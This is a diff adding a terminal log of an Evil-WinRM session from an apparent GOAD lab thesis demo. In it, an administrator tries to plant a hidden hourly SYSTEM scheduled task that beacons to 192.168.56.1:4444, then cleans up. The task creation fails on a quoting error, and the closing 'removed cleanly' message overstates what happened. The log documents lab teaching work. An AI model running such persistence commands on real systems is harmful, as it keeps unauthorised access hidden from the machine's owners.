@@ -1,0 +1,57 @@
+# 2026-06-28T05:08:49-10:00
+# phase: 4.7_committee-demos
+# tag:   05_persistence-scheduled-task
+# command: bash /home/kali/Desktop/GOAD-DOC/4.7_committee-demos/_helpers/persistence_task.sh
+---
+                                        
+[0;34mEvil-WinRM shell v3.9[0m
+                                        
+[0;1;33mWarning: Remote path completions is disabled due to ruby limitation: undefined method `quoting_detection_proc' for module Reline[0m
+                                        
+[0;35mData: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion[0m
+                                        
+[0;34mInfo: Establishing connection to remote endpoint[0m
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> $TaskName = "GOAD_THESIS_BEACON"
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 1 - Create scheduled task '$TaskName' (runs powershell every hour)"
+[1G[*] STEP 1 - Create scheduled task 'GOAD_THESIS_BEACON' (runs powershell every hour)
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> schtasks /create /tn $TaskName /tr "powershell.exe -nop -w hidden -c `"Test-NetConnection 192.168.56.1 -Port 4444`"" /sc HOURLY /ru SYSTEM /f
+[1Gschtasks.exe : ERROR: Invalid argument/option - '192.168.56.1'.
+    + CategoryInfo          : NotSpecified: (ERROR: Invalid ...'192.168.56.1'.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+Type "SCHTASKS /CREATE /?" for usage.[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host ""
+[1G
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 2 - Show task definition (proof it's planted)"
+[1G[*] STEP 2 - Show task definition (proof it's planted)
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> schtasks /query /tn $TaskName /v /fo LIST | Select-String -Pattern 'TaskName|Status|Task To Run|Run As User|Schedule Type|Next Run Time|Author'
+[1Gschtasks.exe : ERROR: The system cannot find the file specified.
+    + CategoryInfo          : NotSpecified: (ERROR: The syst...file specified.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host ""
+[1G
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 3 - Confirm task exists in the task list"
+[1G[*] STEP 3 - Confirm task exists in the task list
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Get-ScheduledTask -TaskName $TaskName | Select TaskName, State, Author, Description | Format-Table -AutoSize
+[1GNo MSFT_ScheduledTask objects found with property 'TaskName' equal to 'GOAD_THESIS_BEACON'.  Verify the value of the property and retry.
+At line:1 char:1
++ Get-ScheduledTask -TaskName $TaskName | Select TaskName, State, Autho ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (GOAD_THESIS_BEACON:String) [Get-ScheduledTask], CimJobException
+    + FullyQualifiedErrorId : CmdletizationQuery_NotFound_TaskName,Get-ScheduledTask
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host ""
+[1G
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 4 - CLEANUP: delete the task"
+[1G[*] STEP 4 - CLEANUP: delete the task
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> schtasks /delete /tn $TaskName /f
+[1Gschtasks.exe : ERROR: The system cannot find the file specified.
+    + CategoryInfo          : NotSpecified: (ERROR: The syst...file specified.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host ""
+[1G
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] STEP 5 - Confirm cleanup"
+[1G[*] STEP 5 - Confirm cleanup
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Get-ScheduledTask -TaskName $TaskName -ErrorAction SilentlyContinue
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> if (-not (Get-ScheduledTask -TaskName $TaskName -ErrorAction SilentlyContinue)) { Write-Host "[+] Task $TaskName has been removed cleanly." }
+[1G[+] Task GOAD_THESIS_BEACON has been removed cleanly.
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> exit
+[1G                                        
+[0;34mInfo: Exiting with code 0[0m
